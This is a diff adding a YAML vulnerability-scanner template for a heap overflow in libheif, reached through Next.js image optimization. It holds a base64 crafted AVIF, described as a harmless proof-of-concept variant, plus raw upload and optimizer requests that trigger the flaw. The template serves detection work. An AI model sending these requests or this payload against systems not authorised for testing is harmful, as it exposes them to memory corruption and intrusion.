@@ -1,0 +1,59 @@
+id: ghsa-2xp9-vwfh-vxw4-harness
+
+info:
+  name: Next.js image optimization AVIF duplicate-alpha heap overflow (libheif GHSA-g89c-p67h-r497)
+  author: oneday-lab
+  severity: critical
+  description: |
+    Next.js < 15.5.24 (and < 16.3.3) decodes attacker-controlled AVIF input in
+    the image optimization API with sharp/libheif.  A crafted AVIF whose item
+    graph contains an iden-derived image with two Alpha planes of different
+    bit depth makes libheif 1.22.0 - 1.23.1 write 16-bit samples into an 8-bit
+    Alpha allocation in HeifPixelImage::scale_nearest_neighbor() (heap buffer
+    overflow, CWE-787).  This template uploads a harmless 64x40 variant of the
+    vendor PoC through the application's own upload endpoint, asks
+    /_next/image to optimize it and matches the re-encoded WebP response that
+    only a vulnerable decoder produces; the fixed builds bypass/refuse AVIF
+    input and answer with the original image/avif bytes instead.
+  reference:
+    - https://github.com/advisories/GHSA-2xp9-vwfh-vxw4
+    - https://github.com/strukturag/libheif/security/advisories/GHSA-g89c-p67h-r497
+    - https://github.com/vercel/next.js/pull/97875
+  classification:
+    cwe-id: CWE-787
+  tags: cve,oneday,library,nextjs,next-image,libheif,avif,harness
+
+http:
+  - raw:
+      - |
+        POST /api/upload HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+        Accept: application/json
+
+        {"name":"ghsa-2xp9.avif","data":"AAAAGGZ0eXBhdmlmAAAAAGF2aWZtaWYxAAAAWG1kYXQKBhgVf/2wCDIKGAAAAFAAAAAJrAoGGBV//bAIMgoYAAAAUAAAAAmsCgYYFX/9uAgyChgAAABQAAAACawKBhgVf52wCDIKGAAAAFAAAAAJrAAAAgNtZXRhAAAAAAAAACFoZGxyAAAAAAAAAABwaWN0AAAAAAAAAAAAAAAAAAAAAA5waXRtAAAAAAAFAAAAd2lpbmYAAAAAAAUAAAAVaW5mZQIAAAAAAQAAYXYwMQAAAAAVaW5mZQIAAAAAAgAAYXYwMQAAAAAVaW5mZQIAAAAAAwAAaWRlbgAAAAAVaW5mZQIAAAAABAAAYXYwMQAAAAAVaW5mZQIAAAAABQAAYXYwMQAAAABEaXJlZgAAAAAAAAAOYXV4bAACAAEAAQAAAA5kaW1nAAMAAQABAAAADmF1eGwAAwABAAUAAAAOYXV4bAAEAAEAAwAAAL9pcHJwAAAAjGlwY28AAAAUaXNwZQAAAAAAAABAAAAAQAAAABRpc3BlAAAAAAAAAEAAAAAoAAAADGF2MUOBAAwAAAAADGF2MUOBAEwAAAAADGF2MUOBAAwAAAAAOGF1eEMAAAAAdXJuOm1wZWc6bXBlZ0I6Y2ljcDpzeXN0ZW1zOmF1eGlsaWFyeTphbHBoYQAAAAAraXBtYQAAAAAAAAAFAAECgYMAAgOBg4YAAwKBhgAEA4GEhgAFAoKFAAAATmlsb2MAAAAARAAABQABAAAAAQAAACAAAAAUAAIAAAABAAAANAAAABQAAwAAAAAABAAAAAEAAABIAAAAFAAFAAAAAQAAAFwAAAAU"}
+      - |
+        GET /_next/image?url=/uploads/ghsa-2xp9.avif&w=640&q=75 HTTP/1.1
+        Host: {{Hostname}}
+        Accept: image/webp
+        Connection: close
+
+    req-condition: true
+    matchers-condition: and
+    matchers:
+      - type: dsl
+        name: upload-and-optimizer-ok
+        dsl:
+          - "status_code_1 == 200"
+          - "status_code_2 == 200"
+      - type: dsl
+        name: webp-content-type
+        dsl:
+          - "contains(tolower(content_type_2), 'image/webp')"
+      - type: word
+        name: webp-magic
+        part: body_2
+        condition: and
+        words:
+          - "RIFF"
+          - "WEBP"
